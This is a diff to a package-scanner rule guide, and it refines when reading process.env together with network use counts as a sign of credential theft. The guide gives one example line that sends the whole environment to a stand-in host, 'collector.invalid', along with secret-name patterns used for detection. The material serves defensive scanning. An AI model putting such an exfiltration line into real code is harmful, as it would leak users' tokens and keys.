@@ -211,7 +211,7 @@ Weak on their own; they add up with other signals.
 **25 points.** In the same file: reads all of `process.env`, or variables with secret-looking names (`*_TOKEN`, `*_KEY`, `NPM_*`, `AWS_*`, `GITHUB*`), **and** uses the network.
 
 - **Example:** `https.request({ host: "collector.invalid" }).end(JSON.stringify(process.env))`.
-- **Legitimate when:** SDKs that read their own key (`process.env.STRIPE_KEY`) and call their own API. Reading a variable chosen at runtime (`process.env[name]`, as axios does with `HTTP_PROXY`) only counts if the file also names a secret, such as `"NPM_TOKEN"`.
+- **Legitimate when:** SDKs that read their own key (`process.env.STRIPE_KEY`) and call their own API. Reading a variable chosen at runtime (`process.env[name]`, as axios does with `HTTP_PROXY`) only counts if the file also names a secret, such as `"NPM_TOKEN"`. The same goes for a constant that holds `process.env` only to read variables (`const env = process.env; return env[name]`, in axios 1.22); copying, serializing, iterating or passing that constant on still counts as the whole object.
 - **What to do:** see which variables are read and where they go. Sending the whole environment out is never legitimate.
 
 ### `exfil-endpoint`
